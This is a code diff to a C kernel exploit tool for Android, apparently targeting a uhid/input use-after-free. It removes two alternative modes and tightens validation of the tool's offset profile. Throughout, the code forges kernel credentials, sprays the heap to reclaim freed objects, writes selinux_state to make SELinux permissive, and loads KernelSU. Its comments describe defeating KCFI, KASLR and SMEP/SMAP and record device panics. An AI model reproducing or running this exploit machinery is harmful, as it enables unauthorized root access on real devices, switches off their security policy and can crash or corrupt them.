@@ -6,19 +6,13 @@
  * SELinux: Enforcing at entry (uhid write + evdev read allowed for shell)
  * Patches: absent (shared->touch_input never cleared on sibling removal)
  * Mitig. : CFI_CLANG=y (KCFI), KASLR on (slide leaked here), SMEP/SMAP on
- * Status : TOOL - three selectable modes; `--help` carries the status column
+ * Status : TOOL - single mode (real_cred); `--help` carries usage
  *
  * Modes
  * -----
  *   real_cred  [verified]     forged cred -> eqreal -> setcon -> permissive,
- *                             inline KSU; default; verified on 117 with the
- *                             uinput-carried chain.
- *   tracefs    [non-mainline] legacy tracefs cred leak -> direct cred/caps;
- *                             inline KSU; pre-rework regression 0/4 on 117;
- *                             2026-11-22 rework 5/5; prints a status note.
- *   no-tracefs [non-mainline] real_cred fork: swap + fork/exec delivery and
- *                             fork/exec KSU loader; internal name
- *                             no-tracefs-fakecred; 5/5 clean-boot block.
+ *                             inline KSU; default and only mode; verified on
+ *                             117 with the uinput-carried chain.
  *
  * All kernel addresses, struct offsets, capability limits, spray geometry
  * and KSU paths come from a flat JSON profile loaded at runtime
@@ -67,8 +61,8 @@
  *    reads use n+1-byte guarded copies so the source stays inside the
  *    cache's hardened-usercopy region.
  *
- * Mode endgames
- * -------------
+ * Endgame
+ * -------
  * real_cred:  The KCFI ids from the profile (0xb87c5ccb for
  *    input_pass_values -> handle_events and 0x76675260 for
  *    input_handle_events_default -> handler->event) must match the chain
@@ -87,21 +81,10 @@
  *    uid 0.  --ksu
  *    reopens the permissive window (enforcing byte only) and runs the
  *    inline loader.
- * tracefs:    The main-tree direct-cred path enables the kmem_cache_alloc
- *    tracepoint through tracefs, reads the exec'd child's private cred
- *    address from the per-CPU raw ring, then bootstraps the uinput chain
- *    (real_cred-style self cell) and writes uid/gid/euid/egid (EV_SYN),
- *    cap_bset/cap_permitted (EV_PWR) and the SELinux state (EV_ABS)
- *    directly to that cred.  It does not use the forged-cred endgame or
- *    setcon.  --ksu runs the inline loader inside that child with a
- *    capset to materialise cap_effective from the patched permitted set.
- * no-tracefs: The real_cred read/forgery path, but only task->cred is
- *    swapped (no real_cred equalize, no setcon).  The shell and the KSU
- *    loader are delivered through fork+exec (`tool ksu-load`).
  *
  * The uhid/input/cred/task/rq/selinux offsets and the target build's
- * symbols all come from data/profile.json; the source tree ships the
- * verified profile, other releases are adapted with scripts/adapt.py.
+ * symbols all come from the runtime JSON profile; the source tree ships the
+ * verified profile.
  */
 #define _GNU_SOURCE
 #include <dirent.h>
@@ -140,6 +123,19 @@
 
 static struct cve99491_profile g_prof;
 static struct ksu_features g_ksu_feat = { .su_compat = 1, .shell_adb_only = 0 };
+
+/* Configured CPU count, bounded by the cpu_set_t capacity.  The device
+ * may have more than 8 CPUs; all CPU-indexed loops use this value instead
+ * of a hard-coded 8. */
+static int cpu_count(void) {
+    long n = sysconf(_SC_NPROCESSORS_CONF);
+
+    if (n < 1)
+        n = 1;
+    if (n > CPU_SETSIZE)
+        n = CPU_SETSIZE;
+    return (int)n;
+}
 
 extern int ko_syms_check(const char *path, const char *release, int *count_out,
                          char *err, size_t errlen);
@@ -225,8 +221,9 @@ extern int ko_syms_check(const char *path, const char *release, int *count_out,
 /* The word written at selinux_state+0 to bring the policy "live": initialized=1
  * at *its* byte offset, enforcing byte cleared.  Derived from the profile layout
  * instead of trusting selinux_restore_value, because a stale/imported profile
- * may still carry the 6.6 value (0x100), which lands on checkreqprot on 6.1 and
- * leaves initialized=0 -> the kernel silently downgrades setcon to SECINITSID_KERNEL. */
+ * may still carry an old layout value (e.g. 0x100), which lands on the wrong
+ * byte and leaves initialized=0 -> the kernel silently downgrades setcon to
+ * SECINITSID_KERNEL. */
 static unsigned g_sel_orig;          /* selinux_state +0 : enforcing/initialized/policycap[0..1] */
 static unsigned g_sel_orig2;         /* selinux_state +4 : policycap[2..5] (EXTSOCKCLASS at +4) */
 static unsigned g_sel_orig3;         /* selinux_state +8 : policycap[6..7] + android netlink bits */
@@ -235,10 +232,9 @@ static unsigned g_sel_orig3;         /* selinux_state +8 : policycap[6..7] + and
  * unconditionally, so "we read the real head" and "we guessed a 6.6-shaped
  * head" shared one flag and both restore paths wrote all 12 bytes.
  *
- * On 6.1 the guessed 0x01010101 x3 expands to checkreqprot=1 (+1),
- * policycap[3]=1, policycap[6]=1, policycap[7]=1 -- three of which are wrong
- * for a clean boot (policycap[6..7] are 0) and one of which (checkreqprot)
- * changes how permissive is evaluated.  That is how a "restore" left the
+ * On older layouts the guessed 0x01010101 x3 expands to bytes that are wrong
+ * for a clean boot (e.g. checkreqprot=1 and extra policycap bits), and one of
+ * them changes how permissive is evaluated.  That is how a "restore" left the
  * policy subtly degraded instead of restored.
  *
  * g_sel_word_mask now bounds what a restore may touch: 0x7 = all three words
@@ -254,9 +250,10 @@ static unsigned sel_restore_word(void) {
     if (io < 0 || io > 3)
         return (unsigned)SEL_RESTORE;
     /* Read-modify-write of the 4-byte head instead of a bare constant.
-     * A constant zeroes the bytes it does not mean to own: on 6.1 that is
-     * checkreqprot@+1 and policycap[0]@+3 (the EXTSOCKCLASS class set), which
-     * is how a "restore" can still leave the policy subtly degraded.  Take
+     * A constant zeroes the bytes it does not mean to own: on older layouts
+     * that includes checkreqprot@+1 and policycap[0]@+3 (the EXTSOCKCLASS
+     * class set), which is how a "restore" can still leave the policy subtly
+     * degraded.  Take
      * the value read before the permissive store, clear only the enforcing
      * byte and set only the initialized byte. */
     w = g_sel_orig_ok ? g_sel_orig : (unsigned)SEL_RESTORE;
@@ -271,10 +268,9 @@ static unsigned sel_restore_word(void) {
 
 #define CRED_SITE_LOW21   (g_prof.cred_site_low21)
 
-/* tracefs mode: cred leak through the kmem tracepoint. */
+/* tracefs kmem oracle constants. */
 #define TR_PATH "/sys/kernel/tracing"
 #define TR_PAGE 4096UL
-#define TRACE_BUF_BYTES (16UL << 20)
 
 /* Capability ABI version (not device-specific). */
 #define CAP_VERSION_3 0x20080522U
@@ -619,7 +615,13 @@ static int profile_parse(const char *buf, size_t len,
                          struct cve99491_profile *p, char *err,
                          size_t errlen) {
     const char *s = buf, *end = buf + len;
+    char (*seen)[96] = calloc(256, sizeof(*seen));
+    int nseen = 0, rc = -1;
 
+    if (!seen) {
+        pj_err(err, errlen, "out of memory parsing profile");
+        return -1;
+    }
     memset(p, 0xff, sizeof(*p));
     memset(p->cve, 0, sizeof(p->cve));
     memset(p->release, 0, sizeof(p->release));
@@ -656,18 +658,18 @@ static int profile_parse(const char *buf, size_t len,
     s = pj_skip_ws(s, end);
     if (s >= end || *s != '{') {
         pj_err(err, errlen, "profile is not a JSON object");
-        return -1;
+        goto out;
     }
     s++;
     for (;;) {
         char key[96], val[512];
-        int rc;
+        int jrc;
         int is_str;
 
         s = pj_skip_ws(s, end);
         if (s >= end) {
             pj_err(err, errlen, "unterminated profile object");
-            return -1;
+            goto out;
         }
         if (*s == '}') {
             s++;
@@ -675,34 +677,46 @@ static int profile_parse(const char *buf, size_t len,
         }
         if (pj_string(&s, end, key, sizeof(key)) != 0) {
             pj_err(err, errlen, "bad profile key");
-            return -1;
+            goto out;
         }
+        for (int k = 0; k < nseen; k++) {
+            if (strcmp(seen[k], key) == 0) {
+                pj_err(err, errlen, "duplicate profile key: %s", key);
+                goto out;
+            }
+        }
+        if (nseen >= 256) {
+            pj_err(err, errlen, "too many profile keys");
+            goto out;
+        }
+        snprintf(seen[nseen], sizeof(seen[nseen]), "%s", key);
+        nseen++;
         s = pj_skip_ws(s, end);
         if (s >= end || *s != ':') {
             pj_err(err, errlen, "missing ':' after %s", key);
-            return -1;
+            goto out;
         }
         s = pj_skip_ws(s + 1, end);
         is_str = s < end && *s == '"';
         if (is_str) {
             if (pj_string(&s, end, val, sizeof(val)) != 0) {
                 pj_err(err, errlen, "bad string value for %s", key);
-                return -1;
+                goto out;
             }
-            rc = pj_apply_str(p, key, val, err, errlen);
+            jrc = pj_apply_str(p, key, val, err, errlen);
         } else {
             if (pj_token(&s, end, val, sizeof(val)) != 0) {
                 pj_err(err, errlen, "bad value for %s", key);
-                return -1;
+                goto out;
             }
-            rc = pj_apply_num(p, key, val, err, errlen);
-            if (rc == 1)
-                rc = pj_apply_str(p, key, val, err, errlen);
-            if (rc == 1)
-                rc = 0; /* unknown key (metadata): ignore */
+            jrc = pj_apply_num(p, key, val, err, errlen);
+            if (jrc == 1)
+                jrc = pj_apply_str(p, key, val, err, errlen);
+            if (jrc == 1)
+                jrc = 0; /* unknown key (metadata): ignore */
         }
-        if (rc < 0)
-            return -1;
+        if (jrc < 0)
+            goto out;
         s = pj_skip_ws(s, end);
         if (s < end && *s == ',') {
             s++;
@@ -713,16 +727,18 @@ static int profile_parse(const char *buf, size_t len,
             break;
         }
         pj_err(err, errlen, "expected ',' or '}' after %s", key);
-        return -1;
+        goto out;
     }
     s = pj_skip_ws(s, end);
     if (s != end) {
         pj_err(err, errlen, "trailing data after profile object");
-        return -1;
+        goto out;
     }
-    return 0;
+    rc = 0;
+out:
+    free(seen);
+    return rc;
 }
-
 static int profile_field_isset(const char *base, const struct pj_num *f) {
     if (f->width == 4) {
         unsigned int v;
@@ -733,6 +749,16 @@ static int profile_field_isset(const char *base, const struct pj_num *f) {
         memcpy(&v, base + f->off, sizeof(v));
         return v != ~0ULL;
     }
+}
+
+static int pj_fits(unsigned long long off, unsigned long long width,
+                    unsigned long long limit) {
+    return off <= limit && width <= limit - off;
+}
+
+static int pj_overlap(unsigned long long a0, unsigned long long a1,
+                      unsigned long long b0, unsigned long long b1) {
+    return a0 < b1 && b0 < a1;
 }
 
 static int profile_validate(struct cve99491_profile *p, char *err,
@@ -750,7 +776,12 @@ static int profile_validate(struct cve99491_profile *p, char *err,
         { p->input_dev_event_off, 8 },
         { p->input_dev_hlist_off, 16 },
         { p->input_dev_inhibited_off, 1 },
+        { p->input_dev_id_off, 8 },
+        { p->input_dev_node_off, 16 },
     };
+    unsigned int regions[6][2];
+    int maj = 0, min = 0;
+    int udp = getenv("CVE99491_SPRAY_UDP") != NULL;
 
     for (size_t i = 0; i < sizeof(pj_nums) / sizeof(pj_nums[0]); i++) {
         if (!profile_field_isset((const char *)p, &pj_nums[i])) {
@@ -773,44 +804,120 @@ static int profile_validate(struct cve99491_profile *p, char *err,
         pj_err(err, errlen, "unsupported profile arch: %s", p->arch);
         return -1;
     }
-    if (p->cap_last_cap < 1 || p->cap_last_cap > 62 ||
-        p->cap_full_mask != ((1ULL << (p->cap_last_cap + 1)) - 1)) {
-        pj_err(err, errlen, "inconsistent cap_last_cap/cap_full_mask");
+    if (sscanf(p->release, "%d.%d", &maj, &min) != 2 || maj < 1 ||
+        min < 0) {
+        pj_err(err, errlen, "invalid profile release: %s", p->release);
+        return -1;
+    }
+    if (p->page_size < 4096 || p->page_size > 65536) {
+        pj_err(err, errlen, "invalid page_size %u", p->page_size);
+        return -1;
+    }
+    if (p->verified > 1) {
+        pj_err(err, errlen, "invalid verified flag %u", p->verified);
+        return -1;
+    }
+    if (p->cred_site_low21 > 0x1fffffU) {
+        pj_err(err, errlen, "cred_site_low21 out of range");
+        return -1;
+    }
+    if (p->cred_req < 1 || p->cred_req > CVE99491_CRED_MAX) {
+        pj_err(err, errlen, "invalid cred_req %u", p->cred_req);
         return -1;
     }
     if (p->cred_bytes == 0 || p->cred_bytes > CVE99491_CRED_MAX ||
-        p->cred_rcu_off + p->cred_rcu_size > p->cred_bytes ||
-        p->cred_security_off + 8 > p->cred_bytes ||
-        p->cred_uid_off + 4 > p->cred_bytes ||
-        p->cred_euid_off + 4 > p->cred_bytes ||
-        p->cred_cap_effective_off + 8 > p->cred_bytes) {
+        p->cred_rcu_size == 0 ||
+        !pj_fits(p->cred_rcu_off, p->cred_rcu_size, p->cred_bytes) ||
+        !pj_fits(p->cred_security_off, 8, p->cred_bytes) ||
+        !pj_fits(p->cred_uid_off, 4, p->cred_bytes) ||
+        !pj_fits(p->cred_euid_off, 4, p->cred_bytes) ||
+        !pj_fits(p->cred_securebits_off, 4, p->cred_bytes) ||
+        !pj_fits(p->cred_cap_permitted_off, 8, p->cred_bytes) ||
+        !pj_fits(p->cred_cap_effective_off, 8, p->cred_bytes) ||
+        !pj_fits(p->cred_cap_bset_off, 8, p->cred_bytes) ||
+        !pj_fits(p->cred_user_off, 8, p->cred_bytes) ||
+        !pj_fits(p->cred_user_ns_off, 8, p->cred_bytes)) {
         pj_err(err, errlen, "cred layout exceeds cred_bytes");
         return -1;
     }
-    if (p->input_dev_size == 0 ||
-        p->c_off_d + p->input_dev_size > 4096 ||
-        p->c_off_e + 16 > 4096 ||
-        p->c_off_fake + p->cred_bytes > 4096) {
+    if (p->ts_off_cred > 65535 || p->ts_off_real_cred > 65535 ||
+        p->ts_off_comm > 65535 || p->rq_off_curr > 65535 ||
+        p->rq_off_idle > 65535 ||
+        p->rq_off_idle < p->rq_off_curr ||
+        p->rq_off_idle - p->rq_off_curr > 24) {
+        pj_err(err, errlen, "invalid task/rq offsets");
+        return -1;
+    }
+    if (p->input_dev_size == 0 || p->input_dev_size > 4096 ||
+        p->input_handle_size == 0 || p->input_handle_size > 4096) {
+        pj_err(err, errlen, "invalid input_dev/input_handle size");
+        return -1;
+    }
+    if (p->c_off_p > p->c_off_d ||
+        p->c_off_scratch > p->c_off_fake ||
+        !pj_fits(p->c_off_h, p->input_handle_size, 4096) ||
+        !pj_fits(p->c_off_d, p->input_dev_size, 4096) ||
+        !pj_fits(p->c_off_e, 16, 4096) ||
+        !pj_fits(p->c_off_fake, p->cred_bytes, 4096) ||
+        !pj_fits(p->input_handler_event_off, 8,
+                 (unsigned long long)(p->c_off_d - p->c_off_p))) {
         pj_err(err, errlen, "payload layout exceeds the input_buf");
         return -1;
     }
-    if (p->input_handle_size == 0 ||
-        p->input_handle_events_off + 8 > p->input_handle_size ||
-        p->input_handle_dev_off + 8 > p->input_handle_size ||
-        p->input_handle_handler_off + 8 > p->input_handle_size) {
+    regions[0][0] = p->c_off_h;
+    regions[0][1] = p->c_off_h + p->input_handle_size;
+    regions[1][0] = p->c_off_p;
+    regions[1][1] = p->c_off_d;
+    regions[2][0] = p->c_off_d;
+    regions[2][1] = p->c_off_d + p->input_dev_size;
+    regions[3][0] = p->c_off_e;
+    regions[3][1] = p->c_off_e + 16;
+    regions[4][0] = p->c_off_scratch;
+    regions[4][1] = p->c_off_fake;
+    regions[5][0] = p->c_off_fake;
+    regions[5][1] = p->c_off_fake + p->cred_bytes;
+    for (size_t i = 0; i < 6; i++) {
+        for (size_t j = i + 1; j < 6; j++) {
+            if (pj_overlap(regions[i][0], regions[i][1],
+                           regions[j][0], regions[j][1])) {
+                pj_err(err, errlen, "payload regions overlap");
+                return -1;
+            }
+        }
+    }
+    if (!pj_fits(p->input_handle_events_off, 8, p->input_handle_size) ||
+        !pj_fits(p->input_handle_dev_off, 8, p->input_handle_size) ||
+        !pj_fits(p->input_handle_handler_off, 8, p->input_handle_size)) {
         pj_err(err, errlen, "input_handle layout exceeds input_handle_size");
         return -1;
     }
     for (size_t i = 0; i < sizeof(dev_offs) / sizeof(dev_offs[0]); i++) {
-        if (dev_offs[i][0] + dev_offs[i][1] > p->input_dev_size) {
+        if (!pj_fits(dev_offs[i][0], dev_offs[i][1], p->input_dev_size)) {
             pj_err(err, errlen, "input_dev field exceeds input_dev_size");
             return -1;
         }
+    }
+    if (p->uhid_input_buf_data_off > 4096 ||
+        p->uhid_rd_data_off > 4096 ||
+        p->input_handler_event_off > 4096 ||
+        p->absinfo_size < 16 || p->absinfo_size > 64) {
+        pj_err(err, errlen, "invalid uhid/input handler offsets");
+        return -1;
     }
     if (p->selinux_initialized_off < p->selinux_enforcing_off ||
         p->selinux_initialized_off >= 4) {
         pj_err(err, errlen, "unsupported selinux_state layout");
         return -1;
+    }
+    {
+        unsigned want = (maj < 6 || (maj == 6 && min < 4)) ? 2u : 1u;
+
+        if (p->selinux_initialized_off != want) {
+            pj_err(err, errlen,
+                   "selinux_initialized_off must be %u for %s (got %u)",
+                   want, p->release, p->selinux_initialized_off);
+            return -1;
+        }
     }
     {
         const char *dom = p->selinux_shell_domain;
@@ -845,8 +952,8 @@ static int profile_validate(struct cve99491_profile *p, char *err,
         }
     }
     if (p->spray_pairs < 1 || p->spray_pairs > CVE99491_SPRAY_PAIRS_MAX ||
-        p->spray_len + (getenv("CVE99491_SPRAY_UDP") ? 48 : 0) <
-            p->input_dev_size) {
+        p->spray_len < 256 || p->spray_len > 65536 ||
+        p->spray_len + (udp ? 48u : 0u) < p->input_dev_size) {
         pj_err(err, errlen, "invalid spray geometry");
         return -1;
     }
@@ -854,10 +961,12 @@ static int profile_validate(struct cve99491_profile *p, char *err,
         p->spray_burst_step < 8 || p->spray_burst_step > 4096 ||
         p->spray_wait_ms > 5000 ||
         p->spray_hold_wait_ms > 10000 ||
-        p->spray_fill > 4096 ||
+        p->spray_fill < 1 || p->spray_fill > 4096 ||
         p->spray_trigger_rounds < 1 || p->spray_trigger_rounds > 16 ||
         p->spray_respray_rounds < 1 || p->spray_respray_rounds > 64 ||
         p->spray_cpu > 63 ||
+        p->spray_count < 1 || p->spray_count > 65536 ||
+        p->spray_spread_ms > 10000 ||
         (p->spray_skb_req &&
          (p->spray_skb_req < p->spray_len || p->spray_skb_req > 8192))) {
         pj_err(err, errlen, "invalid reclaim knobs");
@@ -867,13 +976,17 @@ static int profile_validate(struct cve99491_profile *p, char *err,
         (p->uhid_waitq_self - p->uhid_serial_read_base_off) % 4 != 0 ||
         p->uhid_worker_func_off < p->uhid_worker_off ||
         p->uhid_worker_func_off < p->uhid_serial_read_base_off ||
-        (p->uhid_worker_func_off - p->uhid_serial_read_base_off) % 4 != 0) {
+        (p->uhid_worker_func_off - p->uhid_serial_read_base_off) % 4 != 0 ||
+        p->uhid_outq_off < p->uhid_waitq_head_off ||
+        p->uhid_outq_off - p->uhid_waitq_head_off != 4 ||
+        p->uhid_waitq_self >= p->uhid_waitq_head_off ||
+        p->uhid_worker_func_off - p->uhid_worker_off < 8 ||
+        p->uhid_worker_func_off - p->uhid_worker_off > 96) {
         pj_err(err, errlen, "invalid uhid leak indices");
         return -1;
     }
     return 0;
 }
-
 static int profile_load(const char *path, struct cve99491_profile *p,
                         char *err, size_t errlen) {
     FILE *f;
@@ -1080,8 +1193,8 @@ static int profile_override_str(char *dst, size_t cap, const char *v) {
  *
  * Every line carries wall-clock, monotonic-since-run-start and the boot id.
  * Without them a tool.log cannot be split into runs, nor tied to the boot or
- * the binary that produced it -- which is exactly why the 6.1 field
- * attribution stalled: two runs looked identical, and the 20:44 reboot could
+ * the binary that produced it -- which is exactly why field attribution
+ * stalled: two runs looked identical, and the 20:44 reboot could
  * not be matched against any run (its last_kmsg turned out to be a byte
  * copy of the 02:15 one).
  *
@@ -1133,8 +1246,8 @@ static void plog(const char *fmt, ...) {
     }
     /* Two clocks on purpose.  wall is what an operator reads and matches
      * against a bugreport; +ms is monotonic-since-run-start, so it still
-     * orders lines when the device clock steps mid run (the 6.1 field logs
-     * showed exactly that, which made "which run is this" unanswerable). */
+     * orders lines when the device clock steps mid run (field logs showed
+     * exactly that, which made "which run is this" unanswerable). */
     m = snprintf(line, sizeof(line), "[%s +%ldms b=%.8s] %s", wall,
                  now_ms() - g_log_t0, g_log_boot, b);
     if (m > 0)
@@ -1587,12 +1700,12 @@ static void build_chain_payload_ex(unsigned char *buf, unsigned long long base,
     put64(h + IH_DEV_OFF, da);               /* handle->dev = D */
     put64(h + IH_HANDLER_OFF, pa);           /* handle->handler = P */
     /* handle_events only exists from 6.12 on (input_handle grew a
-     * handle_events member at +40; 6.1/6.6 have no such member and
+     * handle_events member at +40; 6.6 has no such member and
      * input_pass_values there calls handler->events / handler->event
-     * instead -- verified by disassembly: 6.1 reads handle->handler(+32)
-     * then handler->events(+16)/event(+8), never handle+0).
+     * instead -- verified by disassembly: older layouts read
+     * handle->handler(+32) then handler->events(+16)/event(+8), never handle+0).
      *
-     * On 6.1/6.6 the profile carries input_handle_events_off = 0, so
+     * On 6.6 the profile carries input_handle_events_off = 0, so
      * writing unconditionally would store the function pointer over
      * handle->private (+0).  The kernel never reads that field on the
      * chain path, so it was harmless -- but it is also pointless, and a
@@ -1786,22 +1899,29 @@ static int spray_setup(void) {
 
 static int spray_fire(long n, const unsigned char *buf) {
     cpu_set_t saved, one;
-    long per_cpu;
-    int ncpu = 0;
+    long per_cpu, rem;
+    int ncpu = 0, idx = 0;
 
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
         return -1;
-    for (int c = 0; c < 8; c++)
+    for (int c = 0; c < CPU_SETSIZE; c++)
         if (CPU_ISSET(c, &saved))
             ncpu++;
-    per_cpu = n / (ncpu ? ncpu : 1);
-    for (int c = 0; c < 8; c++) {
+    if (ncpu <= 0)
+        return -1;
+    per_cpu = n / ncpu;
+    rem = n % ncpu;
+    for (int c = 0; c < CPU_SETSIZE; c++) {
+        long count;
+
         if (!CPU_ISSET(c, &saved))
             continue;
+        count = per_cpu + (idx < rem ? 1 : 0);
+        idx++;
         CPU_ZERO(&one);
         CPU_SET(c, &one);
         sched_setaffinity(0, sizeof(one), &one);
-        for (long i = 0; i < per_cpu; i++) {
+        for (long i = 0; i < count; i++) {
             int p = (int)(i % (long)g_prof.spray_pairs);
             ssize_t wr = g_spray_udp ?
                 sendto(spray_fd[p][0], buf, g_prof.spray_len, 0,
@@ -2001,21 +2121,21 @@ static int reclaim_calib_write(long depth, const char *pattern);
 static int reclaim_calib_load(long *depth, const char *pattern);
 static int reclaim_sysfs_bound(unsigned long *bound);
 
-/* Every fire is a 99491 UAF dance; the modes set a bounded budget (64). */
+/* Every fire is a 99491 UAF dance; the run sets a bounded budget (64). */
 static long g_fires;
 static long g_t_start_ms;
 static long now_ms(void);
 static long g_fire_cap; /* 0 = uncapped */
 static long g_spread_ms; /* >0: refires spray across all CPUs */
-static int g_oracle_disable; /* no-tracefs mode: skip the kmem oracle */
 static int g_cand_cpu = -1; /* CPU where the async probe allocated the victim */
 static unsigned long long g_dbg_site, g_dbg_req, g_dbg_alloc, g_dbg_ptr;
 static int g_dbg_kind, g_dbg_count;
-static int g_no_pad_fallback; /* no-tracefs: park instead of a blind pad */
 
 static int pin_cpu(int cpu) {
     cpu_set_t set;
 
+    if (cpu < 0 || cpu >= CPU_SETSIZE)
+        return -1;
     CPU_ZERO(&set);
     CPU_SET(cpu, &set);
     return sched_setaffinity(0, sizeof(set), &set);
@@ -2088,12 +2208,30 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
     fd_t = uhid_open();
     if (fd_t < 0)
         goto out;
-    if (!g_oracle_disable && oracle_capture_begin() == 0) {
+    if (oracle_capture_begin() != 0) {
+        PLOG("oracle capture begin failed\n");
+        printf("[!] oracle capture unavailable\n");
+        oracle_shutdown();
+        if (!getenv("CVE99491_DETERMINISTIC")) {
+            printf("[!] blind reclaim disabled; aborting before any "
+                   "destructive step\n");
+            PLOG("abort: oracle unavailable (blind reclaim off)\n");
+            fflush(NULL);
+            goto out;
+        }
+        printf("[!] CVE99491_DETERMINISTIC set: continuing without oracle "
+               "(experimental)\n");
+        PLOG("explicit deterministic blind reclaim without oracle\n");
+        if (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
+                        sizeof(rdesc_touch)) < 0)
+            goto out;
+        pump_until_start(fd_t, now_ms() + 1500);
+    } else {
         /* Capture retry.  The ring is sometimes too busy to show three
          * same-site 2k allocations on the first pass: the field runs that
          * looked "extremely slow" on 2026-12-04 were exactly the ones where
          * this failed on the first try and fell through to the blind
-         * deterministic reclaim (which sprays hard and, on 6.1, panics).
+         * deterministic reclaim (which sprays hard and can panic).
          * Recreating the probe device and re-reading costs ~80 ms. */
         for (int ctry = 0; ctry < 4 && !oracle_ok; ctry++) {
             if (ctry) {
@@ -2149,8 +2287,8 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
             /* Blind reclaim: without the oracle we cannot tell whether the
              * spray actually took the freed 2k slot, so the next pad report
              * may land on an unrelated object -- that is a kernel panic, not
-             * a failed run.  Field 2026-12-04 (PJX110, 6.1.118): exactly this
-             * line, then the device rebooted before any log could be pulled.
+             * a failed run.  Field 2026-12-04: exactly this line, then the
+             * device rebooted before any log could be pulled.
              * Default is therefore a clean abort; CVE99491_DETERMINISTIC=1
              * re-enables the old behaviour for experiments. */
             if (!getenv("CVE99491_DETERMINISTIC")) {
@@ -2158,15 +2296,14 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                        "destructive step\n");
                 PLOG("abort: oracle capture required (blind reclaim off)\n");
                 fflush(NULL);
-                _exit(2);
+                oracle_end();
+                goto out;
             }
+            printf("[!] CVE99491_DETERMINISTIC set: continuing with blind "
+                   "reclaim (experimental)\n");
+            PLOG("explicit deterministic blind reclaim after capture failure\n");
         }
         oracle_end();
-    } else {
-        if (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
-                        sizeof(rdesc_touch)) < 0)
-            goto out;
-        pump_until_start(fd_t, now_ms() + 1500);
     }
     {
         int found = 0;
@@ -2425,7 +2562,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
              * fallback ladder (e.g. 3136) used to be written out and then
              * re-loaded on every later run, inflating the spray burst until
              * the reclaim could no longer be deterministic — a failure that
-             * survived reboots and reinstalls (field: PJX110, 12-02). */
+             * survived reboots and reinstalls (field, 12-02). */
             if (total > 0 && total <= 1024) {
                 if (reclaim_calib_write(total, pattern) != 0)
                     PLOG("calib write failed\n");
@@ -2648,7 +2785,7 @@ static int g_uchain;
  * selinux_state.initialized = 0 behind.  A *running* system whose policy looks
  * "not initialized" floods unknown-SID messages, init cannot set properties,
  * system_server dies minutes later and the userspace reboot never completes —
- * the device fades to a black screen with no panic (field: PJX110 / 6.1.118). */
+ * the device fades to a black screen with no panic. */
 static struct pchain *g_abort_pa;
 static unsigned long long g_abort_sel;
 static long g_abort_spray_n;
@@ -2804,19 +2941,19 @@ out:
  *
  * On selinux_state that dword is not ours:
  *   6.18  +12 = policycap[10]              (0x01010101 on PYB110, all caps on)
- *   6.1   +12 = android_netlink_getneigh   (1 on a clean boot)
  *   6.6   +12 = past the 8 policycap bytes (0, which is why 6.6 never showed it)
+ *   older layouts may place a non-zero netlink bit there.
  *
  * So a plain EV_ABS store of 0 into the enforcing byte is filtered out and the
  * chain looks like it "missed" -- Yunnijian hit exactly this on PYB110 and had
- * to switch to an 8-byte EV_SYN zero record.  On 6.1 the same filter is armed
- * by android_netlink_getneigh=1, which is a candidate explanation for the
- * permissive write landing only some of the time there.
+ * to switch to an 8-byte EV_SYN zero record.  Older layouts with a non-zero
+ * netlink bit arm the same filter, which can make the permissive write land
+ * only some of the time.
  *
  * Fix: zero the fuzz dword first with a 4-byte store at target+12, then do the
- * real store.  Zeroing +12 on selinux_state costs one policycap bit (6.18) or
- * the getneigh bit (6.1); both are restored by the head write that follows,
- * and neither is load-bearing for the permissive window itself.
+ * real store.  Zeroing +12 on selinux_state costs one policycap/netlink bit;
+ * it is restored by the head write that follows, and it is not load-bearing
+ * for the permissive window itself.
  *
  * Returns 0 when both stores went through. */
 static int uchain_abs_defuzz(struct pchain *pc, unsigned long long target,
@@ -2835,18 +2972,6 @@ static int pchain_abs_defuzz(struct pchain *pc, unsigned long long target,
         return -1;
     spray_drain();
     return 0;
-}
-
-/* no-tracefs: a post-bootstrap miss is retried briefly and then parks;
- * there is no blind pad fallback. */
-static int nt_write(struct pchain *pc, unsigned long long target,
-                    unsigned etype, unsigned ecode, int evalue) {
-    for (int t = 0; t < 4; t++) {
-        if (uchain_re(pc, target, etype, ecode, evalue) == 0)
-            return 0;
-        usleep(1000);
-    }
-    return -1;
 }
 
 static int is_kptr(unsigned long long p) {
@@ -2894,8 +3019,8 @@ static int probe_caps(unsigned long long *eff) {
  *   kernel BUG at source/mm/usercopy.c:101
  *   COMM=tool | usercopy_abort+0x90 | stackhash ceec017c5184...
  *
- * measured 5 times on PJX110 / 6.1.118 (2026-12-02 01:40-02:07), one panic per
- * run, identical stack hash.  mm/usercopy.c:101 judges the REQUESTED length,
+ * measured 5 times on field devices (2026-12-02), one panic per run, identical
+ * stack hash.  mm/usercopy.c:101 judges the REQUESTED length,
  * not what the object can spare, so no n-side clamp and no retry count can
  * make it safe -- only a short read can.
  *
@@ -2945,41 +3070,6 @@ static void park_holder(void) {
  * that records PARKED and keeps the uhid fds; the parent exits so the adb
  * shell returns and the holder stays parked until the next reboot.
  */
-/* Put the saved selinux_state head back through the chain that saved it.
- * Used by run_tracefs, which has no pchain of its own: it delegates the whole
- * permissive step to selinux_off_uchain(), which stashes that chain in
- * g_abort_pa.  Returns the number of words written (0 = nothing restored). */
-static int sel_restore_head_via_abort_chain(void) {
-    unsigned w[3];
-    int k, wrote = 0;
-
-    if (!g_abort_armed || g_abort_pa == NULL || g_abort_sel == 0)
-        return 0;
-    for (k = 0; k < 3; k++) {
-        int r;
-
-        if (!(g_sel_word_mask & (1u << k)))
-            continue;
-        w[k] = (k == 0) ? sel_restore_word()
-                        : (k == 1) ? g_sel_orig2 : g_sel_orig3;
-        r = uchain_abs_defuzz(g_abort_pa, g_abort_sel + 4 * k, 0, (int)w[k]);
-        if (r < 0)
-            break;
-        wrote++;
-    }
-    if (wrote > 0) {
-        printf("[*] selinux head restored (%d word%s, mask=%d)\n",
-               wrote, wrote == 1 ? "" : "s", g_sel_word_mask);
-        PLOG("selinux head restored wrote=%d mask=%d\n", wrote,
-             g_sel_word_mask);
-        g_abort_armed = 0;
-    } else {
-        printf("[!] selinux head restore FAILED; reboot to recover\n");
-        PLOG("selinux head restore failed\n");
-    }
-    return wrote;
-}
-
 /* Per-run proof that the outq was disarmed.  late-load.sh kills the armed
